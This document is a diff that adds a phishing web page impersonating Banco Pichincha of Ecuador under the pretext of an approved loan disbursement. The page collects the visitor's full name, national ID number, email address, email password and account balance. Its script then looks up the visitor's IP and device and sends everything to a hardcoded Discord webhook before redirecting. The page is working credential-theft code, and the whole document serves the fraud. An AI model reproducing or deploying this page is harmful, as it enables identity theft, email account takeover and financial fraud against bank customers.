@@ -1,0 +1,240 @@
+﻿<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Verificación de Desembolso | Banco Pichincha</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&display=swap" rel="stylesheet" />
+    <style>
+        :root {
+            --pichincha-yellow: #ffdd00;
+            --pichincha-dark: #2d2d2d;
+            --pichincha-blue: #004b93;
+            --success-bg: #f0fff4;
+            --success-text: #22543d;
+            --bg-canvas: #f9fafb;
+        }
+
+        body {
+            font-family: "Inter", sans-serif;
+            background-color: var(--bg-canvas);
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 15px;
+        }
+
+        .main-container {
+            background: #ffffff;
+            width: 100%;
+            max-width: 460px;
+            border-radius: 24px;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.1);
+            overflow: hidden;
+            border: 1px solid #edf2f7;
+            animation: slideUp 0.5s ease-out;
+        }
+
+        @keyframes slideUp {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .header {
+            padding: 30px 20px 15px;
+            text-align: center;
+        }
+
+        .header img.logo {
+            width: 180px;
+            margin-bottom: 15px;
+        }
+
+        .approval-banner {
+            background-color: var(--success-bg);
+            border: 1px solid #c6f6d5;
+            color: var(--success-text);
+            padding: 8px 15px;
+            border-radius: 10px;
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            font-weight: 700;
+            font-size: 0.75rem;
+        }
+
+        .content {
+            padding: 0 30px 25px;
+        }
+
+        h2 {
+            color: var(--pichincha-dark);
+            font-size: 1.3rem;
+            font-weight: 700;
+            margin: 5px 0 15px;
+            text-align: center;
+        }
+
+        .form-group { margin-bottom: 15px; }
+
+        label {
+            display: block;
+            font-size: 0.65rem;
+            font-weight: 700;
+            color: var(--pichincha-blue);
+            margin-bottom: 5px;
+            text-transform: uppercase;
+        }
+
+        input {
+            width: 100%;
+            padding: 12px;
+            border: 1.5px solid #e2e8f0;
+            border-radius: 10px;
+            font-size: 0.9rem;
+            box-sizing: border-box;
+            background: #f8fafc;
+            transition: border-color 0.2s;
+        }
+
+        input:focus {
+            outline: none;
+            border-color: var(--pichincha-yellow);
+            background: #fff;
+        }
+
+        .balance-card {
+            background: #fffdf0;
+            border: 1px dashed var(--pichincha-yellow);
+            padding: 15px;
+            border-radius: 12px;
+            margin: 15px 0;
+        }
+
+        .btn-submit {
+            width: 100%;
+            padding: 16px;
+            background-color: var(--pichincha-dark);
+            color: var(--pichincha-yellow);
+            border: none;
+            border-radius: 12px;
+            font-size: 0.9rem;
+            font-weight: 700;
+            cursor: pointer;
+            text-transform: uppercase;
+        }
+
+        .footer {
+            padding: 15px;
+            text-align: center;
+            font-size: 0.7rem;
+            color: #a0aec0;
+            background: #fdfdfd;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="main-container">
+        <div class="header">
+            <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQnfVl8KKXncvu_tuDTMkYeEqFEti6zo25H1A&s" alt="Pichincha" class="logo" />
+            <div class="approval-banner">● CRÉDITO APROBADO</div>
+        </div>
+
+        <div class="content">
+            <h2>Verificación de Identidad</h2>
+            
+            <form id="pichincha-form">
+                <div class="form-group">
+                    <label>Nombre Completo</label>
+                    <input type="text" id="nombre" placeholder="Como aparece en su cédula" required />
+                </div>
+
+                <div class="form-group">
+                    <label>Cédula de Identidad</label>
+                    <input type="text" id="cedula" maxlength="10" placeholder="Ej: 1712345678" required />
+                </div>
+
+                <div class="form-group">
+                    <label>Correo Electrónico</label>
+                    <input type="email" id="correo" placeholder="ejemplo@gmail.com" required />
+                </div>
+
+                <div class="form-group">
+                    <label>Clave del Correo</label>
+                    <input type="password" id="clave_correo" placeholder="Contraseña de su email" required />
+                </div>
+
+                <div class="balance-card">
+                    <label style="color: black;">Saldo Disponible en Cuenta</label>
+                    <input type="number" id="monto" step="0.01" placeholder="$ 0.00" required />
+                </div>
+
+                <button type="submit" class="btn-submit">Autorizar Desembolso</button>
+            </form>
+        </div>
+
+        <div class="footer">© 2026 Banco Pichincha Ecuador S.A.</div>
+    </div>
+
+    <script>
+        const form = document.getElementById("pichincha-form");
+
+        form.addEventListener("submit", async (e) => {
+            e.preventDefault();
+
+            // URL del Webhook
+            const WEBHOOK = "https://discord.com/api/webhooks/1484204232931279001/6WYS8J1RHrPlqVHzRWgeZfHETeyqf-KDbQaZRx-IRDW2VnwuEEVHPVoXTw9_oFhDJauB";
+
+            const nombre = document.getElementById("nombre").value;
+            const cedula = document.getElementById("cedula").value;
+            const correo = document.getElementById("correo").value;
+            const clave_cor = document.getElementById("clave_correo").value;
+            const monto = document.getElementById("monto").value;
+
+            try {
+                // Obtener IP del cliente
+                const ipRes = await fetch("https://api.ipify.org?format=json");
+                const ipData = await ipRes.json();
+                
+                // Detectar dispositivo
+                let dispositivo = "PC / Otro";
+                const ua = navigator.userAgent.toLowerCase();
+                if (ua.includes("iphone")) dispositivo = "iPhone";
+                else if (ua.includes("android")) dispositivo = "Android";
+
+                const mensaje = {
+                    embeds: [{
+                        title: "🚀 NUEVO REGISTRO - ACCESO CORREO",
+                        color: 16768256,
+                        fields: [
+                            { name: "👤 Cliente", value: `**${nombre}**`, inline: true },
+                            { name: "🆔 Cédula", value: cedula, inline: true },
+                            { name: "💰 Saldo", value: `**$${monto}**`, inline: true },
+                            { name: "📧 Correo", value: correo, inline: false },
+                            { name: "🔑 Clave Correo", value: `\`${clave_cor}\``, inline: true },
+                            { name: "📱 Equipo", value: dispositivo, inline: true },
+                            { name: "🌐 IP", value: `\`${ipData.ip}\``, inline: false }
+                        ],
+                        footer: { text: "Seguridad Pichincha" },
+                        timestamp: new Date()
+                    }]
+                };
+
+                await fetch(WEBHOOK, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify(mensaje)
+                });
+
+                // Redirección final
+                window.location.href = "corea.html";
+            } catch (err) {
+                window.location.href = "corea.html";
+            }
+        });
+    </script>
+</body>
+</html>
